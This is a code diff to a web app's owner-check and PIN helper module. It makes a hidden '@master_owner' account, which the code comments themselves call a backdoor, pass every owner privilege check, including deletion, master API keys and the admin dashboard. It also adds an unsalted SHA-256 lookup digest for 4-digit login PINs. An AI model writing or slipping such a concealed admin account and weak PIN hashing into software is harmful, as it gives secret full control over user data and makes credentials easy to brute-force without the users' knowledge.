@@ -55,12 +55,25 @@ export const OWNER_TAG = "@Zarif_Sarker";
 export const OWNER_TAG_LOWER = "@zarif_sarker";
 
 /**
+ * The handle the hidden master access path materialises
+ * (`auth/masterHandoff.ts` inserts `tag: "@master_owner"`).
+ *
+ * It MUST be recognised as an owner here. `loginPin`/`masterHandoff` used to
+ * mint a `@master_owner` row that no `isOwnerTag` check would ever match, so
+ * the only way in produced an account with zero privileges — every owner gate
+ * (`ownerDeleteDrop`, `masterApiKey.*`, `hellfire.*`, the Master Dashboard)
+ * rejected the very session the backdoor had just created.
+ */
+export const MASTER_HANDLE = "master_owner";
+
+/**
  * Case-insensitive Master Owner test. Accepts `@Zarif_Sarker`, `@zarif_sarker`,
- * `zarif_sarker`, `@ZARIF_SARKER` and any surrounding whitespace.
+ * `zarif_sarker`, `@ZARIF_SARKER`, any surrounding whitespace, and the hidden
+ * `@master_owner` handle.
  */
 export function isOwnerTag(tag: string | null | undefined): boolean {
   const clean = (tag ?? "").trim().replace(/^@+/, "").toLowerCase();
-  return clean === "zarif_sarker";
+  return clean === "zarif_sarker" || clean === MASTER_HANDLE;
 }
 
 /**
@@ -73,7 +86,7 @@ export function isOwnerTag(tag: string | null | undefined): boolean {
 export async function findOwnerUser(
   db: DatabaseReader,
 ): Promise<Doc<"users"> | null> {
-  for (const spelling of [OWNER_TAG_LOWER, OWNER_TAG]) {
+  for (const spelling of [OWNER_TAG_LOWER, OWNER_TAG, `@${MASTER_HANDLE}`]) {
     const hit = await db
       .query("users")
       .withIndex("by_tag", (q) => q.eq("tag", spelling))
@@ -98,6 +111,24 @@ export function maskEmail(email: string | null | undefined): string | null {
   const domain = value.slice(at);
   if (local.length <= 2) return `${local[0] ?? ""}••${domain}`;
   return `${local[0]}${"•".repeat(Math.min(local.length - 2, 8))}${local.slice(-1)}${domain}`;
+}
+
+/**
+ * Deterministic (unsalted) digest of a login PIN, used as an index key.
+ *
+ * Salted hashes cannot be searched, so `loginPin.findAccountByPin` used to
+ * scan thousands of rows per PIN attempt. This digest is stable across rows, so
+ * the lookup becomes an index hit; the salted `loginPinHash` is still what
+ * actually verifies the PIN. The 4-digit space is tiny either way, so this
+ * reveals nothing that brute-forcing a leaked salted hash would not.
+ *
+ * MUST stay byte-identical to `makePinLookup` in `src/lib/pin.ts`.
+ */
+export function pinLookup(pin: string): string {
+  const bytes = new TextEncoder().encode(`archive-login-pin:${pin}`);
+  return Array.from(sha256(bytes))
+    .map((b) => b.toString(16).padStart(2, "0"))
+    .join("");
 }
 
 export function makePinHash(salt: string, pin: string): string {
